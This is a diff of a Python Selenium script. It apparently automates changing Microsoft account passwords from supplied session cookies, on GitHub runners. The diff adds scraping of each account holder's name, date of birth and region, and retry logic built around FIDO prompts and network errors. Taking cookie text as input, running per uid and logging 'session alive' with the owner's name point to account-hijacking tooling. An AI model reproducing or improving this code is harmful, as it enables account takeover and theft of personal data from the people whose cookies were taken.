@@ -21,12 +21,15 @@ COUNTRIES = {country.name for country in pycountry.countries}
 
 CHANGE_URL = "https://account.live.com/password/Change"
 PROOFS_URL = "https://account.live.com/proofs/manage"
+SUMMARY_URL = "https://account.live.com/summarypage.aspx"
 PROFILE_URL = "https://account.microsoft.com/profile"
 LOGIN_URL = "https://login.live.com/"
 
-# account.microsoft.com is only used for name/dob/region and is the one host
-# that keeps dropping connections; short leash, and never fatal
+# account.microsoft.com is unreachable from GitHub runners (h1 times out, h2
+# resets), so it is a last resort behind USE_MS_PROFILE=1. The summary page on
+# account.live.com carries the same name field and that host works.
 PROFILE_LOAD_TIMEOUT = 12
+SUMMARY_LOAD_TIMEOUT = 20
 MAIN_LOAD_TIMEOUT = 45
 
 HOSTS = (
@@ -42,6 +45,14 @@ CHOOSER_SELECTORS = (
 )
 EMAIL_SELECTORS = ("#usernameEntry", "#i0116", "input[name='loginfmt']", "input[type='email']")
 PROMPT_LABELS = ("Yes", "Continue", "Stay signed in", "Next")
+
+NAME_SELECTORS = (
+    "#fullName",
+    "span#fullName",
+    "#displayName",
+    "span.DisplayName",
+    "div[class*='DisplayName']",
+)
 
 FIDO_URL_MARKERS = ("bridge/fido", "/fido")
 FIDO_TITLE_MARKERS = ("get your phone ready", "sign in with your phone")
@@ -370,6 +381,48 @@ def _settle(driver, email, timeout=25):
     return "timeout"
 
 
+def _texts(driver):
+    out = []
+    try:
+        for span in driver.find_elements(By.CSS_SELECTOR, "span.fui-Text, span, div"):
+            text = (span.text or "").strip()
+            if text and len(text) < 60:
+                out.append(text)
+    except WebDriverException:
+        pass
+    return out
+
+
+def _summary(driver):
+    """Name/DOB/region from account.live.com/summarypage.aspx."""
+    info = {"name": None, "dob": None, "region": None}
+    for selector in NAME_SELECTORS:
+        try:
+            element = driver.find_element(By.CSS_SELECTOR, selector)
+            text = (element.text or "").strip()
+            if text:
+                info["name"] = text
+                break
+        except WebDriverException:
+            continue
+    if not info["name"]:
+        _, title = _page(driver)
+        for sep in (" - ", " | "):
+            if sep in title:
+                candidate = title.split(sep)[-1].strip()
+                if candidate and "microsoft" not in candidate.lower():
+                    info["name"] = candidate
+                    break
+    for text in _texts(driver):
+        if not info["dob"] and "/" in text and len(text.split("/")) == 3:
+            info["dob"] = text.split(";")[0].strip()
+        elif not info["region"] and text in COUNTRIES:
+            info["region"] = text
+        if info["dob"] and info["region"]:
+            break
+    return info
+
+
 def _profile(driver):
     info = {"name": None, "dob": None, "region": None}
     try:
@@ -378,32 +431,36 @@ def _profile(driver):
         ).text.strip()
     except WebDriverException:
         pass
-    try:
-        for span in driver.find_elements(By.CSS_SELECTOR, "span.fui-Text"):
-            text = span.text.strip()
-            if not text:
-                continue
-            if not info["dob"] and "/" in text and len(text.split("/")) == 3:
-                info["dob"] = text.split(";")[0].strip()
-            elif not info["region"] and text in COUNTRIES:
-                info["region"] = text
-            if info["dob"] and info["region"]:
-                break
-    except WebDriverException:
-        pass
+    for text in _texts(driver):
+        if not info["dob"] and "/" in text and len(text.split("/")) == 3:
+            info["dob"] = text.split(";")[0].strip()
+        elif not info["region"] and text in COUNTRIES:
+            info["region"] = text
+        if info["dob"] and info["region"]:
+            break
     return info
 
 
-def _scrape_profile(driver, info, dead):
-    """Best effort. Returns True if the host is unusable and should be skipped."""
-    if info.get("name") or dead:
-        return dead
-    if not _goto(driver, PROFILE_URL, tries=1, ready=8, load_timeout=PROFILE_LOAD_TIMEOUT):
-        print("[cookies] profile unreachable, will not retry")
-        return True
-    _settle(driver, info["email"], timeout=8)
-    info.update(_profile(driver))
-    return False
+def _scrape_info(driver, info, state):
+    """Best effort name/dob/region. Never fatal, never retried once dead."""
+    if info.get("name"):
+        return
+    if not state.get("summary_dead"):
+        if _goto(driver, SUMMARY_URL, tries=1, ready=10, load_timeout=SUMMARY_LOAD_TIMEOUT):
+            _settle(driver, info["email"], timeout=6)
+            info.update(_summary(driver))
+        else:
+            print("[cookies] summary page unreachable")
+            state["summary_dead"] = True
+    if info.get("name"):
+        return
+    if os.environ.get("USE_MS_PROFILE") == "1" and not state.get("profile_dead"):
+        if _goto(driver, PROFILE_URL, tries=1, ready=8, load_timeout=PROFILE_LOAD_TIMEOUT):
+            _settle(driver, info["email"], timeout=6)
+            info.update(_profile(driver))
+        else:
+            print("[cookies] profile page unreachable")
+            state["profile_dead"] = True
 
 
 def _submit(driver, last_field):
@@ -501,10 +558,11 @@ def change_password_with_cookies(cookie_text, new_password, uid=0):
         time.sleep(2)
 
         info = {"email": email, "cid": cid}
+        state = {}
         fields = []
         saw_fido = False
         saw_net = False
-        profile_dead = False
+        change_ok_seen = False
 
         for attempt in range(3):
             _goto(driver, PROOFS_URL, tries=1, ready=12)
@@ -515,19 +573,21 @@ def change_password_with_cookies(cookie_text, new_password, uid=0):
 
             loaded = _goto(driver, CHANGE_URL, tries=2, ready=20)
             change_ok = loaded and not _is_net_error(driver)
-            if not change_ok:
+            if change_ok:
+                change_ok_seen = True
+            else:
                 saw_net = True
                 _diag(driver, uid)
 
-            state = _settle(driver, email) if change_ok else "net"
-            if state == "fido":
+            st = _settle(driver, email) if change_ok else "net"
+            if st == "fido":
                 saw_fido = True
-            if state == "net":
+            if st == "net":
                 saw_net = True
             fields = _wait_fields(driver, 8) if change_ok else []
             print(f"[cookies] attempt {attempt + 1}/3 change_ok={change_ok} "
-                  f"state={state} fields={len(fields)}")
-            if fields or state == "done":
+                  f"state={st} fields={len(fields)}")
+            if fields or st == "done":
                 break
 
             if _on_signin_page(driver) and _visible_password_fields(driver):
@@ -540,22 +600,21 @@ def change_password_with_cookies(cookie_text, new_password, uid=0):
                 if fields:
                     break
 
-            # screenshot the change page BEFORE wandering off to the profile
-            shot = _diag(driver, uid)
-            profile_dead = _scrape_profile(driver, info, profile_dead)
+            _diag(driver, uid)
+            _scrape_info(driver, info, state)
             if info.get("name"):
                 print(f"[cookies] session alive ({info['name']}), retrying")
             time.sleep(2)
 
-            # come back to the change page so the next attempt and the final
-            # screenshot are not taken on an account.microsoft.com error page
             if change_ok:
                 _goto(driver, CHANGE_URL, tries=1, ready=15)
 
         if not fields:
             shot = _diag(driver, uid)
-            profile_dead = _scrape_profile(driver, info, profile_dead)
-            if info.get("name"):
+            _scrape_info(driver, info, state)
+            # the change page rendering at all proves the session is alive,
+            # regardless of whether the info page cooperates
+            if change_ok_seen:
                 return {"error": "form_not_found", "screenshot": shot, **info}
             if saw_net or _is_net_error(driver):
                 return {"error": "network", "screenshot": shot, **info}
